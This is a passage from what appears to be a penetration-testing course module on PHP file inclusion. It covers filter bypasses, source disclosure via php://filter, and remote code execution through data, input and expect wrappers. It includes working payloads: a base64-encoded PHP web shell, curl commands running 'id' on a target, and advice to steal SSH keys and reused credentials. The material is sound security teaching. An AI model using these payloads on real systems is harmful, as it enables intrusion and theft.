+<p>As we can see, LFI attacks can come in different shapes. Another common, and a little bit more advanced, LFI attack is a <code>Second Order Attack</code>. This occurs because many web application functionalities may be insecurely pulling files from the back-end server based on user-controlled parameters.</p>
+<p>For example, a web application may allow us to download our avatar through a URL like (<code>/profile/$username/avatar.png</code>). If we craft a malicious LFI username (e.g. <code>../../../etc/passwd</code>), then it may be possible to change the file being pulled to another local file on the server and grab it instead of our avatar.</p>
+<p>In this case, we would be poisoning a database entry with a malicious LFI payload in our username. Then, another web application functionality would utilize this poisoned entry to perform our attack (i.e. download our avatar based on username value). This is why this attack is called a <code>Second-Order</code> attack.</p>
+<p>Developers often overlook these vulnerabilities, as they may protect against direct user input (e.g. from a <code>?page</code> parameter), but they may trust values pulled from their database, like our username in this case. If we managed to poison our username during our registration, then the attack would be possible.</p>
+<p>Exploiting LFI vulnerabilities using second-order attacks is similar to what we have discussed in this section. The only variance is that we need to spot a function that pulls a file based on a value we indirectly control and then try to control that value to exploit the vulnerability.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> All techniques mentioned in this section should work with any LFI vulnerability, regardless of the back-end development language or framework.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Basic Bypasses<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>In the previous section, we saw several types of attacks that we can use for different types of LFI vulnerabilities. In many cases, we may be facing a web application that applies various protections against file inclusion, so our normal LFI payloads would not work. Still, unless the web application is properly secured against malicious LFI user input, we may be able to bypass the protections in place and reach file inclusion.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Non-Recursive Path Traversal Filters</h2>
+<p>One of the most basic filters against LFI is a search and replace filter, where it simply deletes substrings of (<code>../</code>) to avoid path traversals. For example:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$language</span> = <span class="hljs-title function_ invoke__">str_replace</span>(<span class="hljs-string">'../'</span>, <span class="hljs-string">''</span>, <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>]);
+</code></pre></div><p>The above code is supposed to prevent path traversal, and hence renders LFI useless. If we try the LFI payloads we tried in the previous section, we get the following:
+<img class="md-image" src="../../assets/media/09/0936f9d4d8ebc632.webp" alt="Shipping containers and cranes at a port with PHP include error messages displayed." width="1583" height="504" loading="lazy" decoding="async" data-full="../../assets/media/09/0936f9d4d8ebc632.webp" data-caption="Shipping containers and cranes at a port with PHP include error messages displayed."></p>
+<p>We see that all <code>../</code> substrings were removed, which resulted in a final path being <code>./languages/etc/passwd</code>. However, this filter is very insecure, as it is not <code>recursively removing</code> the <code>../</code> substring, as it runs a single time on the input string and does not apply the filter on the output string. For example, if we use <code>....//</code> as our payload, then the filter would remove <code>../</code> and the output string would be <code>../</code>, which means we may still perform path traversal. Let's try applying this logic to include <code>/etc/passwd</code> again:
+<img class="md-image" src="../../assets/media/dc/dc51bc6980e9240b.webp" alt="Shipping containers and cranes at a port with a list of system user accounts displayed." width="1576" height="681" loading="lazy" decoding="async" data-full="../../assets/media/dc/dc51bc6980e9240b.webp" data-caption="Shipping containers and cranes at a port with a list of system user accounts displayed."></p>
+<p>As we can see, the inclusion was successful this time, and we're able to read <code>/etc/passwd</code> successfully. The <code>....//</code> substring is not the only bypass we can use, as we may use <code>..././</code> or <code>....\/</code> and several other recursive LFI payloads. Furthermore, in some cases, escaping the forward slash character may also work to avoid path traversal filters (e.g. <code>....\/</code>), or adding extra forward slashes (e.g. <code>....////</code>)</p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Encoding</h2>
+<p>Some web filters may prevent input filters that include certain LFI-related characters, like a dot <code>.</code> or a slash <code>/</code> used for path traversals. However, some of these filters may be bypassed by URL encoding our input, such that it would no longer include these bad characters, but would still be decoded back to our path traversal string once it reaches the vulnerable function. Core PHP filters on versions 5.3.4 and earlier were specifically vulnerable to this bypass, but even on newer versions we may find custom filters that may be bypassed through URL encoding.</p>
+<p>If the target web application did not allow <code>.</code> and <code>/</code> in our input, we can URL encode <code>../</code> into <code>%2e%2e%2f</code>, which may bypass the filter. To do so, we can use any online URL encoder utility or use the Burp Suite Decoder tool, as follows:
+<img class="md-image" src="../../assets/media/f9/f98a13bd220d41ac.webp" alt="burp_url_encode" width="1208" height="361" loading="lazy" decoding="async" data-full="../../assets/media/f9/f98a13bd220d41ac.webp" data-caption="burp_url_encode"></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> For this to work we must URL encode all characters, including the dots. Some URL encoders may not encode dots as they are considered to be part of the URL scheme.</p>
+    </div>
+</div>
+<p>Let's try to use this encoded LFI payload against our earlier vulnerable web application that filters <code>../</code> strings:
+<img class="md-image" src="../../assets/media/bb/bb13ebcbafb2d583.webp" alt="Burp Suite Decoder showing path traversal input '../../etc/passwd' and its URL-encoded output." width="1578" height="685" loading="lazy" decoding="async" data-full="../../assets/media/bb/bb13ebcbafb2d583.webp" data-caption="Burp Suite Decoder showing path traversal input '../../etc/passwd' and its URL-encoded output."></p>
+<p>As we can see, we were also able to successfully bypass the filter and use path traversal to read <code>/etc/passwd</code>. Furthermore, we may also use Burp Decoder to encode the encoded string once again to have a <code>double encoded</code> string, which may also bypass other types of filters.</p>
+<p>You may refer to the <a href="https://academy.hackthebox.com/module/details/109" title="Tautan asli mengarah ke HTB Academy: /module/details/109" target="_blank" rel="noopener noreferrer">Command Injections</a> module for more about bypassing various blacklisted characters, as the same techniques may be used with LFI as well.</p>
+<hr>
+<h2 id="section-3-h2-3" class="anchored">Approved Paths</h2>
+<p>Some web applications may also use Regular Expressions to ensure that the file being included is under a specific path. For example, the web application we have been dealing with may only accept paths that are under the <code>./languages</code> directory, as follows:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">preg_match</span>(<span class="hljs-string">'/^\.\/languages\/.+$/'</span>, <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>])) {
+    <span class="hljs-keyword">include</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'language'</span>]);
+} <span class="hljs-keyword">else</span> {
+    <span class="hljs-keyword">echo</span> <span class="hljs-string">'Illegal path specified!'</span>;
+}
+</code></pre></div><p>To find the approved path, we can examine the requests sent by the existing forms, and see what path they use for the normal web functionality. Furthermore, we can fuzz web directories under the same path, and try different ones until we get a match. To bypass this, we may use path traversal and start our payload with the approved path, and then use <code>../</code> to go back to the root directory and read the file we specify, as follows:
+<img class="md-image" src="../../assets/media/bb/bb13ebcbafb2d583.webp" alt="Shipping containers and cranes at a port with a list of system user accounts displayed." width="1578" height="685" loading="lazy" decoding="async" data-full="../../assets/media/bb/bb13ebcbafb2d583.webp" data-caption="Shipping containers and cranes at a port with a list of system user accounts displayed."></p>
+<p>Some web applications may apply this filter along with one of the earlier filters, so we may combine both techniques by starting our payload with the approved path, and then URL encode our payload or use recursive payload.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> All techniques mentioned so far should work with any LFI vulnerability, regardless of the back-end development language or framework.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-3-h2-4" class="anchored">Appended Extension</h2>
+<p>As discussed in the previous section, some web applications append an extension to our input string (e.g. <code>.php</code>), to ensure that the file we include is in the expected extension. With modern versions of PHP, we may not be able to bypass this and will be restricted to only reading files in that extension, which may still be useful, as we will see in the next section (e.g. for reading source code).</p>
+<p>There are a couple of other techniques we may use, but they are <code>obsolete with modern versions of PHP and only work with PHP versions before 5.3/5.4</code>. However, it may still be beneficial to mention them, as some web applications may still be running on older servers, and these techniques may be the only bypasses possible.</p>
+<h4>Path Truncation</h4>
+<p>In earlier versions of PHP, defined strings have a maximum length of 4096 characters, likely due to the limitation of 32-bit systems. If a longer string is passed, it will simply be <code>truncated</code>, and any characters after the maximum length will be ignored. Furthermore, PHP also used to remove trailing slashes and single dots in path names, so if we call (<code>/etc/passwd/.</code>) then the <code>/.</code> would also be truncated, and PHP would call (<code>/etc/passwd</code>). PHP, and Linux systems in general, also disregard multiple slashes in the path (e.g. <code>////etc/passwd</code> is the same as <code>/etc/passwd</code>). Similarly, a current directory shortcut (<code>.</code>) in the middle of the path would also be disregarded (e.g. <code>/etc/./passwd</code>).</p>
+<p>If we combine both of these PHP limitations together, we can create very long strings that evaluate to a correct path. Whenever we reach the 4096 character limitation, the appended extension (<code>.php</code>) would be truncated, and we would have a path without an appended extension. Finally, it is also important to note that we would also need to <code>start the path with a non-existing directory</code> for this technique to work.</p>
+<p>An example of such payload would be the following:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">?language=non_existing_directory/../../../etc/passwd/./././././ REPEATED ~<span class="hljs-number">2048</span> times]
+</code></pre></div><p>Of course, we don't have to manually type <code>./</code> 2048 times (total of 4096 characters), but we can automate the creation of this string with the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n "non_existing_directory/../../../etc/passwd/" &amp;&amp; for i in {1..2048}; do echo -n "./"; done
+non_existing_directory/../../../etc/passwd/./././&lt;SNIP&gt;././././
+</code></pre></div><p>We may also increase the count of <code>../</code>, as adding more would still land us in the root directory, as explained in the previous section. However, if we use this method, we should calculate the full length of the string to ensure only <code>.php</code> gets truncated and not our requested file at the end of the string (<code>/etc/passwd</code>). This is why it would be easier to use the first method.</p>
+<h4>Null Bytes</h4>
+<p>PHP versions before 5.5 were vulnerable to <code>null byte injection</code>, which means that adding a null byte (<code>%00</code>) at the end of the string would terminate the string and not consider anything after it. This is due to how strings are stored in low-level memory, where strings in memory must use a null byte to indicate the end of the string, as seen in Assembly, C, or C++ languages.</p>
+<p>To exploit this vulnerability, we can end our payload with a null byte (e.g. <code>/etc/passwd%00</code>), such that the final path passed to <code>include()</code> would be (<code>/etc/passwd%00.php</code>). This way, even though <code>.php</code> is appended to our string, anything after the null byte would be truncated, and so the path used would actually be <code>/etc/passwd</code>, leading us to bypass the appended extension.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>PHP Filters<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Many popular web applications are developed in PHP, along with various custom web applications built with different PHP frameworks, like Laravel or Symfony. If we identify an LFI vulnerability in PHP web applications, then we can utilize different <a href="https://www.php.net/manual/en/wrappers.php.php" target="_blank" rel="noopener noreferrer">PHP Wrappers</a> to be able to extend our LFI exploitation, and even potentially reach remote code execution.</p>
+<p>PHP Wrappers allow us to access different I/O streams at the application level, like standard input/output, file descriptors, and memory streams. This has a lot of uses for PHP developers. Still, as web penetration testers, we can utilize these wrappers to extend our exploitation attacks and be able to read PHP source code files or even execute system commands. This is not only beneficial with LFI attacks, but also with other web attacks like XXE, as covered in the <a href="https://academy.hackthebox.com/module/details/134" title="Tautan asli mengarah ke HTB Academy: /module/details/134" target="_blank" rel="noopener noreferrer">Web Attacks</a> module.</p>
+<p>In this section, we will see how basic PHP filters are used to read PHP source code, and in the next section, we will see how different PHP wrappers can help us in gaining remote code execution through LFI vulnerabilities.</p>
+<hr>
+<h2 id="section-4-h2-1" class="anchored">Input Filters</h2>
+<p><a href="https://www.php.net/manual/en/filters.php" target="_blank" rel="noopener noreferrer">PHP Filters</a> allow us to transform stream data by applying specific filters during stream operations. To use PHP stream wrappers, we can use schemes such as <code>php://</code>, and we can access the PHP filter wrapper with <code>php://filter/</code> to apply filters to a resource.</p>
+<p>The <code>filter</code> wrapper has several parameters, but the main ones we require for our attack are <code>resource</code> and <code>read</code>. The <code>resource</code> parameter is required for filter wrappers, and with it we can specify the stream we would like to apply the filter on (e.g. a local file), while the <code>read</code> parameter can apply different filters on the input resource, so we can use it to specify which filter we want to apply on our resource.</p>
+<p>There are four different types of filters available for use, which are <a href="https://www.php.net/manual/en/filters.string.php" target="_blank" rel="noopener noreferrer">String Filters</a>, <a href="https://www.php.net/manual/en/filters.convert.php" target="_blank" rel="noopener noreferrer">Conversion Filters</a>, <a href="https://www.php.net/manual/en/filters.compression.php" target="_blank" rel="noopener noreferrer">Compression Filters</a>, and <a href="https://www.php.net/manual/en/filters.encryption.php" target="_blank" rel="noopener noreferrer">Encryption Filters</a>. You can read more about each filter on their respective link, but the filter that is useful for LFI attacks is the <code>convert.base64-encode</code> filter, under <code>Conversion Filters</code>.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">Fuzzing for PHP Files</h2>
+<p>The first step would be to fuzz for different available PHP pages with a tool like <code>ffuf</code> or <code>gobuster</code>, as covered in the <a href="https://academy.hackthebox.com/module/details/54" title="Tautan asli mengarah ke HTB Academy: /module/details/54" target="_blank" rel="noopener noreferrer">Attacking Web Applications with Ffuf</a> module:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -w /opt/useful/seclists/Discovery/Web-Content/directory-list-2.3-small.txt:FUZZ -u http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/FUZZ.php
+
+...SNIP...
+
+index                   [Status: 200, Size: 2652, Words: 690, Lines: 64]
+config                  [Status: 302, Size: 0, Words: 1, Lines: 1]
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> Unlike normal web application usage, we are not restricted to pages with HTTP response code 200, as we have local file inclusion access, so we should be scanning for all codes, including `301`, `302` and `403` pages, and we should be able to read their source code as well.</p>
+    </div>
+</div>
+<p>Even after reading the sources of any identified files, we can <code>scan them for other referenced PHP files</code>, and then read those as well, until we are able to capture most of the web application's source or have an accurate image of what it does. It is also possible to start by reading <code>index.php</code> and scanning it for more references and so on, but fuzzing for PHP files may reveal some files that may not otherwise be found that way.</p>
+<hr>
+<h2 id="section-4-h2-3" class="anchored">Standard PHP Inclusion</h2>
+<p>In previous sections, if you tried to include any php files through LFI, you would have noticed that the included PHP file gets executed, and eventually gets rendered as a normal HTML page. For example, let's try to include the <code>config.php</code> page (<code>.php</code> extension appended by web application):
+<img class="md-image" src="../../assets/media/d8/d8c398a83b349ce4.webp" alt="Shipping containers and cranes at a port." width="1589" height="170" loading="lazy" decoding="async" data-full="../../assets/media/d8/d8c398a83b349ce4.webp" data-caption="Shipping containers and cranes at a port."></p>
+<p>As we can see, we get an empty result in place of our LFI string, since the <code>config.php</code> most likely only sets up the web app configuration and does not render any HTML output.</p>
+<p>This may be useful in certain cases, like accessing local PHP pages we do not have access over (i.e. SSRF), but in most cases, we would be more interested in reading the PHP source code through LFI, as source codes tend to reveal important information about the web application. This is where the <code>base64</code> php filter gets useful, as we can use it to base64 encode the php file, and then we would get the encoded source code instead of having it being executed and rendered. This is especially useful for cases where we are dealing with LFI with appended PHP extensions, because we may be restricted to including PHP files only, as discussed in the previous section.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> The same applies to web application languages other than PHP, as long as the vulnerable function can execute files. Otherwise, we would directly get the source code, and would not need to use extra filters/functions to read the source code. Refer to the functions table in section 1 to see which functions have which privileges.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-4-h2-4" class="anchored">Source Code Disclosure</h2>
+<p>Once we have a list of potential PHP files we want to read, we can start disclosing their sources with the <code>base64</code> PHP filter. Let's try to read the source code of <code>config.php</code> using the base64 filter, by specifying <code>convert.base64-encode</code> for the <code>read</code> parameter and <code>config</code> for the <code>resource</code> parameter, as follows:</p>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text">php://<span class="hljs-built_in">filter</span>/<span class="hljs-built_in">read</span>=<span class="hljs-built_in">convert</span>.base64-encode/resource=config
+</code></pre></div><p><img class="md-image" src="../../assets/media/9a/9a285c7b7487c2ce.webp" alt="Shipping containers and cranes at a port with encoded text displayed." width="1593" height="170" loading="lazy" decoding="async" data-full="../../assets/media/9a/9a285c7b7487c2ce.webp" data-caption="Shipping containers and cranes at a port with encoded text displayed."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> We intentionally left the resource file at the end of our string, as the <code>.php</code> extension is automatically appended to the end of our input string, which would make the resource we specified be <code>config.php</code>.</p>
+    </div>
+</div>
+<p>As we can see, unlike our attempt with regular LFI, using the base64 filter returned an encoded string instead of the empty result we saw earlier. We can now decode this string to get the content of the source code of <code>config.php</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'PD9waHAK...SNIP...KICB9Ciov' | base64 -d
+
+...SNIP...
+
+if ($_SERVER['REQUEST_METHOD'] == 'GET' &amp;&amp; realpath(__FILE__) == realpath($_SERVER['SCRIPT_FILENAME'])) {
+  header('HTTP/1.0 403 Forbidden', TRUE, 403);
+  die(header('location: /index.php'));
+}
+
+...SNIP...
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Tip:</b> When copying the base64 encoded string, be sure to copy the entire string or it will not fully decode. You can view the page source to ensure you copy the entire string.</p>
+    </div>
+</div>
+<p>We can now investigate this file for sensitive information like credentials or database keys and start identifying further references and then disclose their sources.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>PHP Wrappers<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>So far in this module, we have been exploiting file inclusion vulnerabilities to disclose local files through various methods. From this section, we will start learning how we can use file inclusion vulnerabilities to execute code on the back-end servers and gain control over them.</p>
+<p>We can use many methods to execute remote commands, each of which has a specific use case, as they depend on the back-end language/framework and the vulnerable function's capabilities. One easy and common method for gaining control over the back-end server is by enumerating user credentials and SSH keys, and then use those to login to the back-end server through SSH or any other remote session. For example, we may find the database password in a file like <code>config.php</code>, which may match a user's password in case they re-use the same password. Or we can check the <code>.ssh</code> directory in each user's home directory, and if the read privileges are not set properly, then we may be able to grab their private key (<code>id_rsa</code>) and use it to SSH into the system.</p>
+<p>Other than such trivial methods, there are ways to achieve remote code execution directly through the vulnerable function without relying on data enumeration or local file privileges. In this section, we will start with remote code execution on PHP web applications. We will build on what we learned in the previous section, and will utilize different <code>PHP Wrappers</code> to gain remote code execution. Then, in the upcoming sections, we will learn other methods to gain remote code execution that can be used with PHP and other languages as well.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Data</h2>
+<p>The <a href="https://www.php.net/manual/en/wrappers.data.php" target="_blank" rel="noopener noreferrer">data</a> wrapper can be used to include external data, including PHP code. However, the data wrapper is only available to use if the (<code>allow_url_include</code>) setting is enabled in the PHP configurations. So, let's first confirm whether this setting is enabled, by reading the PHP configuration file through the LFI vulnerability.</p>
+<h4>Checking PHP Configurations</h4>
+<p>To do so, we can include the PHP configuration file found at (<code>/etc/php/X.Y/apache2/php.ini</code>) for Apache or at (<code>/etc/php/X.Y/fpm/php.ini</code>) for Nginx, where <code>X.Y</code> is your install PHP version. We can start with the latest PHP version, and try earlier versions if we couldn't locate the configuration file. We will also use the <code>base64</code> filter we used in the previous section, as <code>.ini</code> files are similar to <code>.php</code> files and should be encoded to avoid breaking. Finally, we'll use cURL or Burp instead of a browser, as the output string could be very long and we should be able to properly capture it:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl "http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=php://filter/read=convert.base64-encode/resource=../../../../etc/php/7.4/apache2/php.ini"
+&lt;!DOCTYPE html&gt;
+
+&lt;html lang="en"&gt;
+...SNIP...
+ &lt;h2&gt;Containers&lt;/h2&gt;
+    W1BIUF0KCjs7Ozs7Ozs7O
+    ...SNIP...
+    4KO2ZmaS5wcmVsb2FkPQo=
+&lt;p class="read-more"&gt;
+</code></pre></div><p>Once we have the base64 encoded string, we can decode it and <code>grep</code> for <code>allow_url_include</code> to see its value:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'W1BIUF0KCjs7Ozs7Ozs7O...SNIP...4KO2ZmaS5wcmVsb2FkPQo=' | base64 -d | grep allow_url_include
+
+allow_url_include = On
+</code></pre></div><p>Excellent! We see that we have this option enabled, so we can use the <code>data</code> wrapper. Knowing how to check for the <code>allow_url_include</code> option can be very important, as <code>this option is not enabled by default</code>, and is required for several other LFI attacks, like using the <code>input</code> wrapper or for any RFI attack, as we'll see next. It is not uncommon to see this option enabled, as many web applications rely on it to function properly, like some WordPress plugins and themes, for example.</p>
+<h4>Remote Code Execution</h4>
+<p>With <code>allow_url_include</code> enabled, we can proceed with our <code>data</code> wrapper attack. As mentioned earlier, the <code>data</code> wrapper can be used to include external data, including PHP code. We can also pass it <code>base64</code> encoded strings with <code>text/plain;base64</code>, and it has the ability to decode them and execute the PHP code.</p>
+<p>So, our first step would be to base64 encode a basic PHP web shell, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo '&lt;?php system($_GET["cmd"]); ?&gt;' | base64
+
+PD9waHAgc3lzdGVtKCRfR0VUWyJjbWQiXSk7ID8+Cg==
+</code></pre></div><p>Now, we can URL encode the base64 string, and then pass it to the data wrapper with <code>data://text/plain;base64,</code>. Finally, we can use pass commands to the web shell with <code>&amp;cmd=&lt;COMMAND&gt;</code>:
+<img class="md-image" src="../../assets/media/63/63a1369f50ebe9f1.webp" alt="Shipping containers and cranes at a port with a PHP notice about an undefined variable." width="1406" height="305" loading="lazy" decoding="async" data-full="../../assets/media/63/63a1369f50ebe9f1.webp" data-caption="Shipping containers and cranes at a port with a PHP notice about an undefined variable."></p>
+<p>We may also use cURL for the same attack, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -s 'http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWyJjbWQiXSk7ID8%2BCg%3D%3D&amp;cmd=id' | grep uid
+            uid=33(www-data) gid=33(www-data) groups=33(www-data)
+</code></pre></div><hr>
+<h2 id="section-5-h2-2" class="anchored">Input</h2>
+<p>Similar to the <code>data</code> wrapper, the <a href="https://www.php.net/manual/en/wrappers.php.php" target="_blank" rel="noopener noreferrer">input</a> wrapper can be used to include external input and execute PHP code. The difference between it and the <code>data</code> wrapper is that we pass our input to the <code>input</code> wrapper as a POST request's data. So, the vulnerable parameter must accept POST requests for this attack to work. Finally, the <code>input</code> wrapper also depends on the <code>allow_url_include</code> setting, as mentioned earlier.</p>
+<p>To repeat our earlier attack but with the <code>input</code> wrapper, we can send a POST request to the vulnerable URL and add our web shell as POST data. To execute a command, we would pass it as a GET parameter, as we did in our previous attack:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -s -X POST --data '&lt;?php system($_GET["cmd"]); ?&gt;' "http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=php://input&amp;cmd=id" | grep uid
+            uid=33(www-data) gid=33(www-data) groups=33(www-data)
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> To pass our command as a GET request, we need the vulnerable function to also accept GET request (i.e. use <code>$_REQUEST</code>). If it only accepts POST requests, then we can put our command directly in our PHP code, instead of a dynamic web shell (e.g. <code>&lt;\?php system('id')?&gt;</code>)</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-5-h2-3" class="anchored">Expect</h2>
+<p>Finally, we may utilize the <a href="https://www.php.net/manual/en/wrappers.expect.php" target="_blank" rel="noopener noreferrer">expect</a> wrapper, which allows us to directly run commands through URL streams. Expect works very similarly to the web shells we've used earlier, but don't need to provide a web shell, as it is designed to execute commands.</p>
+<p>However, <code>expect</code> is an external wrapper, so it needs to be manually installed and enabled on the back-end server, though some web apps rely on it for their core functionality, so we may find it in specific cases. We can check whether it is configured to load on the back-end server just like we did with <code>allow_url_include</code> earlier, but we’d <code>grep</code> for <code>expect</code> instead:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'W1BIUF0KCjs7Ozs7Ozs7O...SNIP...4KO2ZmaS5wcmVsb2FkPQo=' | base64 -d | grep expect
+
+extension=expect
+</code></pre></div><p>As we can see, the <code>extension=expect</code> directive is present in the configuration, which indicates the server is configured to attempt to load the <code>expect</code> extension. However, this doesn’t guarantee the extension is actually functional at runtime, as it could fail to load due to a multitude of reasons. Therefore, to confirm that it is actually available, we need to test it directly by attempting command execution using the <code>expect://</code> wrapper and then passing the command we want to execute, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -s "http://&lt;SERVER_IP&gt;:&lt;PORT&gt;/index.php?language=expect://id" | grep uid
+
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+</code></pre></div><p>As we can see, executing commands through the <code>expect</code> module is fairly straightforward, as this module was designed for command execution, as mentioned earlier. The <a href="https://academy.hackthebox.com/module/details/134" title="Tautan asli mengarah ke HTB Academy: /module/details/134" target="_blank" rel="noopener noreferrer">Web Attacks</a> module also covers using the <code>expect</code> module with XXE vulnerabilities, so if you have a good understanding of how to use it here, you should be set up for using it with XXE.</p>
+<p>These are the most common three PHP wrappers for directly executing system commands through LFI vulnerabilities. We'll also cover the <code>phar</code> and <code>zip</code> wrappers in upcoming sections, which we may use with web applications that allow file uploads to gain remote execution through LFI vulnerabilities.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Remote File Inclusion (RFI)<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>So far in this module, we have been mainly focusing on <code>Local File Inclusion (LFI)</code>. However, in some cases, we may also be able to include remote files "<a href="https://owasp.org/www-project-web-security-testing-guide/v42/4-Web_Application_Security_Testing/07-Input_Validation_Testing/11.2-Testing_for_Remote_File_Inclusion" target="_blank" rel="noopener noreferrer">Remote File Inclusion (RFI)</a>", if the vulnerable function allows the inclusion of remote URLs. This allows two main benefits:</p>
+<ol>
+<li>Enumerating local-only ports and web applications (i.e. SSRF)</li>
+<li>Gaining remote code execution by including a malicious script that we host</li>
+</ol>
+<p>In this section, we will cover how to gain remote code execution through RFI vulnerabilities. The <a href="https://academy.hackthebox.com/module/details/145" title="Tautan asli mengarah ke HTB Academy: /module/details/145" target="_blank" rel="noopener noreferrer">Server-side Attacks</a> module covers various <code>SSRF</code> techniques, which may also be used with RFI vulnerabilities.</p>
+<h2 id="section-6-h2-1" class="anchored">Local vs. Remote File Inclusion</h2>
+<p>When a vulnerable function allows us to include remote files, we may be able to host a malicious script, and then include it in the vulnerable page to execute malicious functions and gain remote code execution. If we refer to the table on the first section, we see that the following are some of the functions that (if vulnerable) would allow RFI:</p>
+<div class="table-wrap"><table><thead>
+<tr>
+<th><strong>Function</strong></th>
+<th style="text-align:center"><strong>Read Content</strong></th>
+<th style="text-align:center"><strong>Execute</strong></th>
+<th style="text-align:center"><strong>Remote URL</strong></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>PHP</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>include()</code>/<code>include_once()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><code>file_get_contents()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><strong>Java</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>import</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><strong>.NET</strong></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+<td style="text-align:center"></td>
+</tr>
+<tr>
+<td><code>@Html.RemotePartial()</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">❌</td>
+<td style="text-align:center">✅</td>
+</tr>
+<tr>
+<td><code>include</code></td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+<td style="text-align:center">✅</td>
+</tr>
+</tbody>
+</table></div><p>As we can see, almost any RFI vulnerability is also an LFI vulnerability, as any function that allows including remote URLs usually also allows including local ones. However, an LFI may not necessarily be an RFI. This is primarily because of three reasons:</p>
+<ol>
+<li>The vulnerable function may not allow including remote URLs</li>
